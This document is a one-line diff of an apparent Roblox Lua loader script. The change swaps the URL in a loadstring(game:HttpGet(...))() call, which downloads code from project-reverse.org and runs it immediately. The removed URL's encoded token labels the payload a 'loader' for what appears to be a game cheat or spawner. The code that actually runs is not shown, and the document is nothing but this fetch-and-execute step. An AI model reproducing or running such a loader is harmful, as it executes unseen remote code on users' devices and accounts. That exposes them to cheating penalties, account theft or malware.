@@ -1,1 +1,1 @@
-loadstring(game:HttpGet("https://api.project-reverse.org/run/eyJpZCI6IjRjYzI5OTRjLWMzZGEtNDY3Yi05MjMxLWVkZDk3MWNiNjhlOSIsImtpbmQiOiJsb2FkZXIiLCJ2aXN1YWwiOnsiaWQiOiJzYWJzcGF3bmJyYWlucm90In19"))()
+loadstring(game:HttpGet("https://project-reverse.org/api/run/d1b95dcf4de9475bafb1972487674426"))()
